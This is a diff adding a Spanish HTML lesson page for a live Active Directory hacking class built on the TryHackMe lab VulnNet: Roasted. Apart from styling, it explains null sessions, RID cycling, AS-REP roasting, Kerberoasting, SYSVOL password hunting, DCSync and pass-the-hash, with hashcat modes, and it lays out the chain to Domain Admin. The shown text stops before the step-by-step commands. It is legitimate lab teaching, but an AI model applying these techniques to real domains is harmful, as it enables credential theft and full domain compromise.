@@ -1,0 +1,518 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Clase final — AD en vivo</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=JetBrains+Mono:wght@300;400;600&family=Syne:wght@400;700&display=swap" rel="stylesheet">
+<style>
+/*
+VOICE: profesor de hacking hablando claro, directo, sin humo — estilo Brian Dextre (BSCP prep)
+IDEA: una consola/terminal de entrenamiento: cada módulo es un "nivel" que desbloqueas
+PICTURE: diagramas vivos (OSI, handshake, Kerberos) y herramientas que funcionan dentro de la página
+COLOUR and TYPE: estilo Smuggling — fondo #060810 con grilla, acento #06d6a0; Orbitron + JetBrains Mono + Syne
+LAYOUT: sidebar de módulos con progreso + columna de lectura; en móvil nav horizontal
+*/
+:root{
+  color-scheme:dark;
+  --bg:#060810;--surface:#0c0f1a;--card:#111827;--border:#1f2937;
+  --accent:#06d6a0;--accent2:#ef4444;--accent3:#f59e0b;--accent4:#818cf8;--accent5:#60a5fa;
+  --text:#e2e8f0;--muted:#6b7280;--soft:#94a3b8;--dim:#1e293b;
+}
+*{margin:0;padding:0;box-sizing:border-box;min-width:0}
+html{scroll-padding-top:80px}
+body{background:var(--bg);color:var(--text);font-family:'Syne',system-ui,sans-serif;overflow-x:clip;font-size:16px}
+body::before{content:'';position:fixed;inset:0;background-image:linear-gradient(rgba(6,214,160,.03) 1px,transparent 1px),linear-gradient(90deg,rgba(6,214,160,.03) 1px,transparent 1px);background-size:40px 40px;pointer-events:none;z-index:0}
+a{color:var(--accent)}
+code{font-family:'JetBrains Mono',monospace;font-size:.88em;background:var(--dim);color:#a7f3d0;padding:1px 6px;border-radius:3px;overflow-wrap:anywhere}
+
+/* LAYOUT */
+.app{position:relative;z-index:1;display:grid;grid-template-columns:280px minmax(0,1fr);min-height:100vh}
+aside{position:sticky;top:0;height:100vh;overflow-y:auto;border-right:1px solid var(--border);background:rgba(6,8,16,.94);backdrop-filter:blur(14px);padding:24px 0 40px}
+.brand{padding:0 22px 20px;border-bottom:1px solid var(--border);margin-bottom:12px}
+.brand-t{font-family:'Orbitron',sans-serif;font-weight:900;font-size:20px;color:#fff;letter-spacing:1px;line-height:1.1}
+.brand-t em{color:var(--accent);font-style:normal}
+.brand-s{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--muted);margin-top:8px;letter-spacing:1px}
+.prog{margin-top:16px}
+.prog-bar{height:6px;background:var(--dim);border-radius:4px;overflow:hidden}
+.prog-fill{height:100%;width:0;background:linear-gradient(90deg,var(--accent),var(--accent4));transition:width .4s}
+.prog-txt{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--soft);margin-top:6px;display:flex;justify-content:space-between}
+.nav-group{font-family:'JetBrains Mono',monospace;font-size:10px;letter-spacing:3px;color:var(--muted);text-transform:uppercase;padding:16px 22px 6px}
+.nbtn{display:flex;align-items:center;gap:10px;width:100%;text-align:left;background:none;border:none;border-left:2px solid transparent;color:var(--soft);font-family:'Syne',sans-serif;font-size:14px;padding:9px 22px;cursor:pointer;transition:all .15s;min-height:40px}
+.nbtn:hover{color:#fff;background:rgba(6,214,160,.04)}
+.nbtn.active{color:var(--accent);border-left-color:var(--accent);background:rgba(6,214,160,.07)}
+.nbtn .nn{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--accent);opacity:.55;width:22px;flex:none}
+.nbtn.active .nn{opacity:1}
+.nbtn .ck{margin-left:auto;font-size:12px;color:var(--accent);opacity:0}
+.nbtn.done .ck{opacity:1}
+.nbtn:focus-visible,button:focus-visible,input:focus-visible,select:focus-visible,textarea:focus-visible{outline:2px solid var(--accent);outline-offset:2px}
+
+main{max-width:1020px;width:100%;margin:0 auto;padding:48px clamp(16px,4vw,56px) 80px}
+
+/* HERO */
+.hero{position:relative;padding:20px 0 40px;border-bottom:1px solid var(--border);margin-bottom:40px;overflow:hidden}
+.glow{position:absolute;top:-120px;left:-120px;width:420px;height:420px;background:radial-gradient(circle,rgba(6,214,160,.10) 0%,transparent 70%);pointer-events:none}
+.glow2{position:absolute;bottom:-140px;right:-80px;width:380px;height:380px;background:radial-gradient(circle,rgba(129,140,248,.08) 0%,transparent 70%);pointer-events:none}
+.eyebrow{font-family:'JetBrains Mono',monospace;font-size:11px;letter-spacing:4px;color:var(--accent);text-transform:uppercase;margin-bottom:16px;display:flex;align-items:center;gap:10px}
+.eyebrow::after{content:'';flex:1;max-width:80px;height:1px;background:var(--accent);opacity:.4}
+h1{font-family:'Orbitron',sans-serif;font-size:clamp(32px,5.4vw,66px);font-weight:900;color:#fff;line-height:1;letter-spacing:-1px;margin-bottom:16px}
+h1 em{color:var(--accent);font-style:normal}
+.meta{font-family:'JetBrains Mono',monospace;font-size:12px;color:var(--muted);display:flex;gap:22px;flex-wrap:wrap;margin-top:18px}
+.meta span{display:flex;align-items:center;gap:6px}
+.dot{width:6px;height:6px;border-radius:50%;background:var(--accent);display:inline-block}
+
+/* SECTIONS */
+.section{display:none;animation:fadeUp .35s ease}
+.section.active{display:block}
+@keyframes fadeUp{from{opacity:0;transform:translateY(12px)}to{opacity:1;transform:none}}
+@media (prefers-reduced-motion:reduce){.section{animation:none}.lab-badge::before{animation:none!important}.pk{transition:none!important}}
+.shead{margin-bottom:36px;padding-bottom:22px;border-bottom:1px solid var(--border)}
+.slabel{font-family:'JetBrains Mono',monospace;font-size:11px;letter-spacing:4px;color:var(--accent);text-transform:uppercase;margin-bottom:10px}
+h2{font-family:'Orbitron',sans-serif;font-size:clamp(22px,3.2vw,36px);font-weight:700;color:#fff;letter-spacing:1px;line-height:1.15}
+.sintro{color:var(--soft);font-size:16px;line-height:1.75;margin-top:14px;max-width:70ch}
+h3{font-family:'Orbitron',sans-serif;font-size:16px;font-weight:700;color:var(--accent3);letter-spacing:1px;margin:44px 0 14px;display:flex;align-items:center;gap:10px;line-height:1.3}
+h3::before{content:'';width:3px;height:16px;background:var(--accent3);border-radius:2px;flex:none}
+h4{font-size:15px;font-weight:700;color:#fff;margin:20px 0 8px}
+p{color:var(--soft);line-height:1.8;margin-bottom:16px;font-size:16px}
+li{color:var(--soft);line-height:1.75;font-size:15.5px}
+ul.l,ol.l{margin:0 0 18px 22px}
+ul.l li,ol.l li{margin-bottom:6px}
+strong{color:var(--text)}
+
+/* CODE */
+.code-wrap{margin:18px 0 26px;border:1px solid var(--border);border-radius:6px;overflow:hidden}
+.code-header{background:var(--dim);padding:9px 16px;display:flex;align-items:center;justify-content:space-between;gap:10px}
+.code-title{font-family:'JetBrains Mono',monospace;font-size:11px;letter-spacing:1.5px;color:var(--soft);text-transform:uppercase;flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.code-dots{display:flex;gap:6px;flex:none}
+.code-dots span{width:8px;height:8px;border-radius:50%}
+.code-dots span:nth-child(1){background:#ef4444}.code-dots span:nth-child(2){background:#f59e0b}.code-dots span:nth-child(3){background:#22c55e}
+pre{background:var(--surface);padding:20px 22px;font-family:'JetBrains Mono',monospace;font-size:13px;line-height:1.85;overflow-x:auto;white-space:pre;color:var(--text)}
+.g{color:#06d6a0}.r{color:#ef4444}.y{color:#f59e0b}.b{color:#60a5fa}.p{color:#c084fc}.gr{color:#6b7280}.w{color:#fff}.o{color:#fb923c}
+.copy-btn{font-family:'JetBrains Mono',monospace;font-size:11px;letter-spacing:1px;padding:5px 12px;background:none;border:1px solid var(--border);color:var(--soft);cursor:pointer;border-radius:3px;flex:none}
+.copy-btn:hover{border-color:var(--accent);color:var(--accent)}
+
+/* CALLOUTS */
+.callout{border-left:3px solid;padding:16px 20px;margin:20px 0;border-radius:0 6px 6px 0;font-size:15px;line-height:1.7;color:var(--soft)}
+.callout-label{font-family:'JetBrains Mono',monospace;font-size:11px;letter-spacing:3px;text-transform:uppercase;margin-bottom:8px;font-weight:600}
+.callout.tip{border-color:var(--accent);background:rgba(6,214,160,.05)}.callout.tip .callout-label{color:var(--accent)}
+.callout.warn{border-color:var(--accent3);background:rgba(245,158,11,.05)}.callout.warn .callout-label{color:var(--accent3)}
+.callout.danger{border-color:var(--accent2);background:rgba(239,68,68,.05)}.callout.danger .callout-label{color:var(--accent2)}
+.callout.info{border-color:var(--accent4);background:rgba(129,140,248,.05)}.callout.info .callout-label{color:var(--accent4)}
+
+/* DIAGRAM */
+.diagram{background:var(--surface);border:1px solid var(--border);border-radius:6px;padding:26px;margin:20px 0;font-family:'JetBrains Mono',monospace;font-size:12px;overflow-x:auto}
+.diagram-title{font-size:11px;letter-spacing:3px;color:var(--muted);text-transform:uppercase;margin-bottom:18px}
+.flow{display:flex;align-items:center;gap:8px;margin:10px 0;flex-wrap:wrap}
+.node{padding:6px 14px;border:1px solid;font-size:12px;letter-spacing:1px;border-radius:3px;white-space:nowrap}
+.node.client{border-color:#60a5fa;color:#60a5fa;background:rgba(96,165,250,.08)}
+.node.proxy{border-color:#f59e0b;color:#f59e0b;background:rgba(245,158,11,.08)}
+.node.backend{border-color:#06d6a0;color:#06d6a0;background:rgba(6,214,160,.08)}
+.node.attack{border-color:#ef4444;color:#ef4444;background:rgba(239,68,68,.08)}
+.node.purple{border-color:#818cf8;color:#818cf8;background:rgba(129,140,248,.08)}
+.arrow{color:var(--muted);font-size:13px;white-space:nowrap}
+.parrow{color:#ef4444;white-space:nowrap}
+
+/* CARDS */
+.grid-2{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,250px),1fr));gap:16px;margin:20px 0}
+.grid-3{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,200px),1fr));gap:14px;margin:20px 0}
+.card{background:var(--card);border:1px solid var(--border);border-radius:6px;padding:20px;transition:border-color .2s}
+.card:hover{border-color:rgba(6,214,160,.5)}
+.card h4{font-family:'Orbitron',sans-serif;font-size:13px;color:#fff;margin:0 0 8px;letter-spacing:1px}
+.card p{font-size:14.5px;margin:0;line-height:1.65}
+.card .k{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--accent);letter-spacing:2px;margin-bottom:8px;display:block}
+
+/* TABLE */
+.scroll{overflow-x:auto;margin:18px 0 26px}
+table{width:100%;border-collapse:collapse;font-size:14px}
+th{font-family:'JetBrains Mono',monospace;font-size:11px;letter-spacing:1.5px;text-transform:uppercase;color:var(--muted);padding:11px 14px;border-bottom:1px solid var(--border);text-align:left;white-space:nowrap}
+td{padding:11px 14px;border-bottom:1px solid rgba(31,41,55,.55);color:var(--soft);vertical-align:top;line-height:1.55}
+td code{white-space:nowrap}
+tr:hover td{background:rgba(6,214,160,.025)}
+.badge{font-family:'JetBrains Mono',monospace;font-size:11px;padding:2px 9px;border-radius:3px;letter-spacing:.5px;white-space:nowrap;display:inline-block}
+.badge.c{background:rgba(6,214,160,.1);color:var(--accent);border:1px solid rgba(6,214,160,.25)}
+.badge.w2{background:rgba(245,158,11,.1);color:var(--accent3);border:1px solid rgba(245,158,11,.25)}
+.badge.d{background:rgba(239,68,68,.1);color:var(--accent2);border:1px solid rgba(239,68,68,.25)}
+.badge.i{background:rgba(129,140,248,.1);color:var(--accent4);border:1px solid rgba(129,140,248,.25)}
+.badge.bl{background:rgba(96,165,250,.1);color:var(--accent5);border:1px solid rgba(96,165,250,.25)}
+
+/* STEPS / TIMELINE */
+.step{display:flex;gap:18px;margin:18px 0;align-items:flex-start}
+.step-num{font-family:'Orbitron',monospace;font-size:12px;color:var(--accent);border:1px solid rgba(6,214,160,.3);min-width:38px;height:38px;display:flex;align-items:center;justify-content:center;border-radius:4px;flex-shrink:0;background:rgba(6,214,160,.05)}
+.step-content{flex:1}
+.step-content p{margin-bottom:6px}
+.timeline{position:relative;padding-left:28px;margin:10px 0 20px}
+.timeline::before{content:'';position:absolute;left:6px;top:8px;bottom:8px;width:1px;background:var(--border)}
+.tl-item{position:relative;padding:0 0 20px 20px}
+.tl-item::before{content:'';position:absolute;left:-26px;top:6px;width:12px;height:12px;border:2px solid var(--accent);background:var(--bg);transform:rotate(45deg)}
+.tl-label{font-family:'JetBrains Mono',monospace;font-size:12px;color:var(--accent);letter-spacing:1.5px;margin-bottom:4px}
+.tl-item p{font-size:15px;margin:0}
+
+.mental{background:var(--dim);border:1px solid var(--border);border-radius:6px;padding:22px;margin:20px 0}
+.mental .mm{font-family:'JetBrains Mono',monospace;font-size:11px;letter-spacing:3px;color:var(--accent4);text-transform:uppercase;margin-bottom:10px}
+.mental p{margin:0}
+
+/* INTERACTIVE TOOL PANEL */
+.tool{background:linear-gradient(180deg,rgba(6,214,160,.05),rgba(129,140,248,.03));border:1px solid rgba(6,214,160,.25);border-radius:8px;padding:22px;margin:24px 0}
+.tool-h{font-family:'JetBrains Mono',monospace;font-size:11px;letter-spacing:3px;color:var(--accent);text-transform:uppercase;margin-bottom:14px;display:flex;align-items:center;gap:8px}
+.tool-h::before{content:'▶';animation:blink 1.4s infinite}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:0}}
+.row{display:flex;gap:12px;flex-wrap:wrap;align-items:flex-end;margin-bottom:12px}
+.fld{display:flex;flex-direction:column;gap:6px;flex:1 1 160px}
+.fld label{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--soft);letter-spacing:1px}
+input[type=text],input[type=number],select,textarea{background:var(--surface);border:1px solid var(--border);color:var(--text);font-family:'JetBrains Mono',monospace;font-size:16px;padding:10px 12px;border-radius:4px;width:100%;min-height:44px}
+textarea{min-height:90px;resize:vertical;font-size:14px}
+input:focus,select:focus,textarea:focus{border-color:var(--accent)}
+.btn{font-family:'JetBrains Mono',monospace;font-size:12px;letter-spacing:1px;padding:10px 16px;min-height:44px;background:rgba(6,214,160,.08);border:1px solid rgba(6,214,160,.4);color:var(--accent);cursor:pointer;border-radius:4px;text-transform:uppercase}
+.btn:hover{background:rgba(6,214,160,.16)}
+.btn.ghost{background:none;border-color:var(--border);color:var(--soft)}
+.btn.ghost:hover{border-color:var(--accent);color:var(--accent)}
+.btn.on{background:var(--accent);color:#04120d}
+.out{background:var(--surface);border:1px solid var(--border);border-radius:4px;padding:14px 16px;font-family:'JetBrains Mono',monospace;font-size:13px;line-height:1.8;color:var(--text);overflow-x:auto;white-space:pre-wrap;word-break:break-all}
+.kv{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,190px),1fr));gap:10px}
+.kv div{background:var(--surface);border:1px solid var(--border);border-radius:4px;padding:10px 12px}
+.kv b{display:block;font-family:'JetBrains Mono',monospace;font-size:10.5px;letter-spacing:1.5px;color:var(--muted);text-transform:uppercase;font-weight:400;margin-bottom:4px}
+.kv span{font-family:'JetBrains Mono',monospace;font-size:14px;color:var(--accent);word-break:break-all}
+.big{font-family:'Orbitron',sans-serif;font-size:clamp(22px,4vw,34px);color:var(--accent);font-weight:700}
+
+/* OSI */
+.osi{display:grid;grid-template-columns:minmax(0,300px) minmax(0,1fr);gap:18px;margin:20px 0}
+.osi-stack{display:flex;flex-direction:column;gap:4px}
+.osi-l{display:flex;align-items:center;gap:12px;padding:11px 14px;border:1px solid var(--border);border-radius:4px;background:var(--surface);cursor:pointer;color:var(--soft);font-size:14px;text-align:left;font-family:'Syne',sans-serif;min-height:44px}
+.osi-l .n{font-family:'Orbitron',sans-serif;font-size:13px;width:22px;color:var(--muted)}
+.osi-l:hover{border-color:var(--accent4)}
+.osi-l.on{border-color:var(--accent);color:#fff;background:rgba(6,214,160,.08)}
+.osi-l.on .n{color:var(--accent)}
+.osi-d{background:var(--card);border:1px solid var(--border);border-radius:6px;padding:22px}
+.osi-d h4{font-family:'Orbitron',sans-serif;color:var(--accent);margin-top:0}
+.osi-d dl{display:grid;grid-template-columns:110px minmax(0,1fr);gap:8px 14px;font-size:14px}
+.osi-d dt{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--muted);text-transform:uppercase;letter-spacing:1px;padding-top:3px}
+.osi-d dd{color:var(--soft);line-height:1.6}
+
+/* SEQUENCE / STEPPER */
+.seq{background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:20px;margin:20px 0}
+.seq-actors{display:grid;gap:8px;margin-bottom:16px}
+.actor{text-align:center;font-family:'JetBrains Mono',monospace;font-size:11.5px;padding:8px 4px;border:1px solid var(--border);border-radius:4px;color:var(--soft);transition:all .25s}
+.actor.hot{border-color:var(--accent);color:var(--accent);background:rgba(6,214,160,.08);box-shadow:0 0 18px rgba(6,214,160,.15)}
+.seq-lane{position:relative;height:46px;margin-bottom:14px}
+.pk{position:absolute;top:8px;padding:6px 10px;border-radius:4px;font-family:'JetBrains Mono',monospace;font-size:12px;white-space:nowrap;border:1px solid var(--accent);color:var(--accent);background:rgba(6,214,160,.1);transition:left .6s ease,opacity .3s;transform:translateX(-50%)}
+.pk.back{border-color:var(--accent4);color:var(--accent4);background:rgba(129,140,248,.1)}
+.pk.bad{border-color:var(--accent2);color:var(--accent2);background:rgba(239,68,68,.1)}
+.seq-txt{min-height:120px}
+.seq-txt h4{margin-top:0;color:var(--accent)}
+.seq-ctl{display:flex;gap:10px;align-items:center;flex-wrap:wrap;margin-top:14px}
+.seq-ctl .cnt{font-family:'JetBrains Mono',monospace;font-size:12px;color:var(--muted);margin-left:auto}
+
+/* QUIZ */
+.quiz{border:1px solid var(--border);border-radius:8px;padding:22px;margin:40px 0 10px;background:var(--card)}
+.quiz-h{font-family:'Orbitron',sans-serif;font-size:15px;color:#fff;margin-bottom:4px}
+.quiz-s{font-family:'JetBrains Mono',monospace;font-size:11.5px;color:var(--muted);margin-bottom:18px}
+.qq{margin-bottom:20px}
+.qq-t{color:var(--text);font-size:15.5px;margin-bottom:10px;line-height:1.55}
+.qq-o{display:grid;gap:6px}
+.qo{text-align:left;background:var(--surface);border:1px solid var(--border);color:var(--soft);font-family:'Syne',sans-serif;font-size:14.5px;padding:10px 14px;border-radius:4px;cursor:pointer;min-height:44px;line-height:1.45}
+.qo:hover:not([disabled]){border-color:var(--accent4);color:#fff}
+.qo.ok{border-color:var(--accent);color:var(--accent);background:rgba(6,214,160,.08)}
+.qo.ko{border-color:var(--accent2);color:var(--accent2);background:rgba(239,68,68,.08)}
+.qo[disabled]{cursor:default}
+.qx{font-size:14px;color:var(--soft);margin-top:8px;padding:10px 14px;border-left:2px solid var(--accent4);background:rgba(129,140,248,.05);display:none;line-height:1.6}
+.qx.show{display:block}
+.qscore{font-family:'JetBrains Mono',monospace;color:var(--accent);font-size:13px}
+
+/* MODULE FOOTER */
+.mfoot{display:flex;gap:12px;flex-wrap:wrap;justify-content:space-between;align-items:center;margin-top:44px;padding-top:24px;border-top:1px solid var(--border)}
+.donebtn.on{background:var(--accent);color:#04120d;border-color:var(--accent)}
+
+/* GLOSSARY */
+.gl{display:grid;gap:10px;margin-top:16px}
+.gli{background:var(--card);border:1px solid var(--border);border-radius:6px;padding:14px 18px}
+.gli b{font-family:'JetBrains Mono',monospace;color:var(--accent);font-size:14px;font-weight:600}
+.gli .cat{float:right;font-family:'JetBrains Mono',monospace;font-size:10.5px;color:var(--muted);letter-spacing:1px;text-transform:uppercase}
+.gli p{margin:6px 0 0;font-size:14.5px;line-height:1.6}
+.chips{display:flex;gap:6px;flex-wrap:wrap;margin:12px 0}
+.chip{font-family:'JetBrains Mono',monospace;font-size:11.5px;padding:6px 12px;border:1px solid var(--border);border-radius:20px;background:none;color:var(--soft);cursor:pointer;min-height:34px}
+.chip.on{border-color:var(--accent);color:var(--accent);background:rgba(6,214,160,.08)}
+
+/* ROADMAP */
+.road{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,220px),1fr));gap:12px;margin:20px 0}
+.rm{background:var(--card);border:1px solid var(--border);border-radius:6px;padding:16px;cursor:pointer;text-align:left;color:inherit;font-family:inherit;transition:all .15s;position:relative;min-height:44px}
+.rm:hover{border-color:var(--accent);transform:translateY(-2px)}
+.rm .rn{font-family:'Orbitron',sans-serif;font-size:22px;color:var(--accent);opacity:.75}
+.rm .rt{font-family:'Orbitron',sans-serif;font-size:13px;color:#fff;margin:6px 0;letter-spacing:.5px}
+.rm .rd{font-size:13.5px;color:var(--soft);line-height:1.5}
+.rm.done::after{content:'✓';position:absolute;top:12px;right:14px;color:var(--accent);font-family:'JetBrains Mono',monospace}
+
+details.gli>summary::before{content:'▸';color:var(--accent);font-family:'JetBrains Mono',monospace}
+details.gli[open]>summary::before{content:'▾'}
+details.gli>summary::-webkit-details-marker{display:none}
+footer{text-align:center;padding:30px;border-top:1px solid var(--border);font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--muted);letter-spacing:2px;position:relative;z-index:1}
+
+/* MOBILE */
+@media (max-width:1000px){
+  .app{grid-template-columns:minmax(0,1fr)}
+  aside{position:sticky;top:0;height:auto;z-index:50;padding:10px 0 0;border-right:0;border-bottom:1px solid var(--border)}
+  .brand{display:flex;align-items:center;gap:14px;padding:0 16px 10px;margin:0;border:0}
+  .brand-s{display:none}
+  .brand-t{font-size:15px;white-space:nowrap}
+  .prog{margin:0;flex:1}
+  .nav-group{display:none}
+  .navlist{display:flex;overflow-x:auto;scroll-snap-type:x proximity}
+  .nbtn{width:auto;white-space:nowrap;border-left:0;border-bottom:2px solid transparent;padding:10px 14px;flex:none}
+  .nbtn.active{border-bottom-color:var(--accent)}
+  .nbtn .ck{display:none}
+  main{padding-top:28px}
+}
+@media (max-width:640px){
+  .osi{grid-template-columns:minmax(0,1fr)}
+  .osi-d dl{grid-template-columns:minmax(0,1fr)}
+  .step{gap:12px}
+  pre{font-size:12px;padding:16px}
+  .diagram{padding:18px}
+  table{font-size:13px}
+  .stack thead{display:none}
+  .stack tr{display:grid;padding-block:10px;border-bottom:1px solid var(--border)}
+  .stack td{display:flow-root;border:0;padding:3px 0;padding-inline-start:7.5em;text-align:start}
+  .stack td::before{content:attr(data-l);float:inline-start;width:7em;margin-inline-start:-7.5em;white-space:normal;font-family:'JetBrains Mono',monospace;font-size:10.5px;color:var(--muted);text-transform:uppercase;padding-top:2px}
+  .stack td:empty{display:none}
+}
+
+.topnav{position:sticky;top:0;z-index:50;display:flex;gap:4px;background:rgba(6,8,16,.94);backdrop-filter:blur(14px);border-bottom:1px solid var(--border);border-top:1px solid var(--border);padding:0 max(16px,calc((100vw - 1020px)/2 + 40px))}
+.topnav a{flex:none;font-family:'JetBrains Mono',monospace;font-size:12px;letter-spacing:1.5px;text-transform:uppercase;color:var(--soft);text-decoration:none;padding:14px 14px;border-bottom:2px solid transparent}
+.topnav a:hover{color:var(--accent);border-bottom-color:var(--accent)}
+section{scroll-margin-top:70px}
+.chain{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,100px),1fr));gap:8px;margin-top:18px}
+.link{background:var(--card);border:1px solid var(--border);border-radius:6px;padding:12px 10px;cursor:pointer;text-align:left;display:flex;flex-direction:column;gap:4px;color:inherit;font-family:inherit;min-height:44px;position:relative}
+.link:hover{border-color:var(--accent4)}
+.link.on{border-color:var(--accent);background:rgba(6,214,160,.08)}
+.link .ln{font-family:'Orbitron',sans-serif;font-size:18px;color:var(--accent)}
+.link .lt{font-family:'JetBrains Mono',monospace;font-size:12.5px;color:#fff}
+.link .lg{font-size:12.5px;color:var(--soft);line-height:1.35}
+.stepbox{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:16px 18px;margin:12px 0}
+.stepbox[open]{border-color:rgba(6,214,160,.45)}
+.stepbox summary{display:flex;gap:16px;align-items:center;cursor:pointer;list-style:none;min-height:44px}
+.stepbox summary::-webkit-details-marker{display:none}
+.stepbox summary strong{font-size:16px}
+.stepbox .badge{white-space:normal;line-height:1.5}
+html{overflow-x:clip}
+</style>
+</head>
+<body>
+<div style="position:relative;z-index:1">
+<header class="hero" style="max-width:1020px;margin:0 auto;padding:48px clamp(16px,4vw,56px) 36px">
+  <div class="glow"></div><div class="glow2"></div>
+  <div class="eyebrow">SENATI · DC05 · Clase final</div>
+  <h1>ACTIVE DIRECTORY<br><em>EN VIVO</em></h1>
+  <p class="sintro">Hoy no hay laboratorio nuevo: me van a ver comprometer un controlador de dominio de principio a fin en <strong>TryHackMe · VulnNet: Roasted</strong>. Cada paso del ataque es un concepto de teoría. Al final de la clase, cada uno debe poder explicar <strong>por qué</strong> funcionó cada comando.</p>
+  <div class="meta">
+    <span><i class="dot"></i>Máquina: VulnNet: Roasted (Easy, Windows)</span>
+    <span><i class="dot" style="background:var(--accent3)"></i>Dominio: vulnnet-rst.local</span>
+    <span><i class="dot" style="background:var(--accent4)"></i>8 pasos · 8 conceptos</span>
+    <span><i class="dot" style="background:var(--accent2)"></i>by Brian Dextre</span>
+  </div>
+</header>
+
+<nav class="topnav scroll"><a href="#plan">Plan</a><a href="#teoria">Teoría mínima</a><a href="#cadena">La cadena</a><a href="#pasos">Paso a paso</a><a href="#defensa">Defensa</a><a href="#quiz">Quiz</a><a href="#tarea">Tarea</a></nav>
+
+<main style="max-width:1020px;margin:0 auto;padding:20px clamp(16px,4vw,56px) 80px">
+
+<section id="plan">
+  <h3>Plan de la clase</h3>
+  <div class="scroll"><table class="stack">
+    <thead><tr><th>Bloque</th><th>Tiempo</th><th>Qué pasa</th></tr></thead>
+    <tbody>
+      <tr><td><strong>1 · Teoría mínima</strong></td><td>20 min</td><td>Los 8 conceptos que vamos a ver explotados, con el mapa de la cadena</td></tr>
+      <tr><td><strong>2 · Resolución en vivo</strong></td><td>70 min</td><td>Yo resuelvo; antes de cada comando, ustedes predicen qué va a pasar</td></tr>
+      <tr><td><strong>3 · Defensa</strong></td><td>15 min</td><td>Qué control habría cortado cada paso y qué evento lo delata</td></tr>
+      <tr><td><strong>4 · Quiz y cierre</strong></td><td>15 min</td><td>Quiz, tarea (Attacktive Directory) y cierre del módulo</td></tr>
+    </tbody>
+  </table></div>
+  <div class="callout info">
+    <div class="callout-label">// Regla de la clase</div>
+    Antes de cada comando, pausa: <strong>“¿Qué esperamos que devuelva y por qué?”</strong>. Si no saben responder, el comando todavía es magia. Copien en su bitácora: hora, comando, resultado y el concepto.
+  </div>
+</section>
+
+<section id="teoria">
+  <h3>Teoría mínima: lo que necesitas para seguir la clase</h3>
+  <div class="grid-2">
+    <div class="card"><span class="k">CONTROLADOR DE DOMINIO</span><p>Servidor que guarda la base de AD (<code>NTDS.dit</code>) con los hashes de <strong>todos</strong> los usuarios y que autentica a todos. Si ves 53 + 88 + 389 + 445 abiertos, es un DC.</p></div>
+    <div class="card"><span class="k">SESIÓN NULA / INVITADO</span><p>Conectarse a SMB sin credenciales o con <code>guest</code>. El recurso <code>IPC$</code> permite hablar RPC con el DC y, si está mal configurado, preguntarle cosas.</p></div>
+    <div class="card"><span class="k">SID Y RID</span><p>Cada cuenta tiene un SID: <code>S-1-5-21-…-<strong>RID</strong></code>. Los RID son correlativos (500 Administrator, 1000+ usuarios), así que se pueden “recorrer” para listar usuarios: <strong>RID cycling</strong>.</p></div>
+    <div class="card"><span class="k">PREAUTENTICACIÓN KERBEROS</span><p>Para pedir un TGT, el usuario cifra la hora con su hash. Si la cuenta tiene la preauth desactivada, <strong>cualquiera</strong> pide el AS-REP por ella y se lleva algo cifrado con su hash.</p></div>
+    <div class="card"><span class="k">SPN</span><p>Nombre de un servicio ligado a una cuenta. Cualquier usuario del dominio puede pedir un ticket (TGS) para cualquier SPN, y ese ticket va cifrado con el hash de la <strong>cuenta de servicio</strong>.</p></div>
+    <div class="card"><span class="k">NETLOGON / SYSVOL</span><p>Carpetas compartidas de los DC con scripts y políticas. <strong>Todo usuario del dominio las lee.</strong> Los admins dejan ahí scripts… con contraseñas.</p></div>
+    <div class="card"><span class="k">DCSYNC</span><p>Pedirle al DC, por el protocolo de replicación (DRSUAPI), los hashes de todos. Lo pueden hacer Domain Admins, Enterprise Admins y los propios DC.</p></div>
+    <div class="card"><span class="k">PASS-THE-HASH</span><p>NTLM responde al desafío usando el hash, no la contraseña. Tener el hash NT = poder autenticarse. No hace falta crackearlo.</p></div>
+  </div>
+
+  <h4>Kerberos en 6 líneas (dónde nacen los dos “roasting”)</h4>
+  <div class="code-wrap">
+    <div class="code-header"><div class="code-dots"><span></span><span></span><span></span></div><div class="code-title">El flujo y sus ataques</div></div>
+<pre><span class="b">1 AS-REQ</span>   usuario → KDC   <span class="gr">"dame un TGT" + hora cifrada con MI hash (preauth)</span>
+<span class="b">2 AS-REP</span>   KDC → usuario   <span class="gr">TGT (cifrado con krbtgt) + llave de sesión cifrada con MI hash</span>
+           <span class="r">↳ sin preauth: cualquiera la pide → AS-REP ROASTING   (hashcat -m 18200)</span>
+<span class="b">3 TGS-REQ</span>  usuario → KDC   <span class="gr">"dame un ticket para MSSQLSvc/…" + mi TGT</span>
+<span class="b">4 TGS-REP</span>  KDC → usuario   <span class="gr">ticket de servicio cifrado con el hash de la CUENTA DEL SERVICIO</span>
+           <span class="r">↳ cualquier usuario lo pide → KERBEROASTING            (hashcat -m 13100)</span>
+<span class="b">5 AP-REQ</span>   usuario → servicio  <span class="gr">presento el ticket; el servicio lo descifra con su hash</span></pre>
+  </div>
+</section>
+
+<section id="cadena">
+  <h3>La cadena de ataque de hoy</h3>
+  <p>Haz clic en cada eslabón para ver la teoría detrás. Esta es la escalera típica de un pentest interno: <strong>sin credenciales → usuario → servicio → Domain Admin → dominio completo</strong>.</p>
+  <div class="chain" id="chain"></div>
+  <div class="card" id="chainOut" style="margin-top:14px"></div>
+  <div class="callout tip">
+    <div class="callout-label">// Dos caminos, una lección</div>
+    En esta máquina hay <strong>dos rutas</strong> válidas después de crackear a <code>t-skid</code>: ir por Kerberoasting hasta <code>enterprise-core-vn</code> (bandera de usuario) o ir directo a <code>NETLOGON</code>. Haremos las dos: en AD casi siempre hay más de un camino, y por eso BloodHound existe.
+  </div>
+</section>
+
+<section id="pasos">
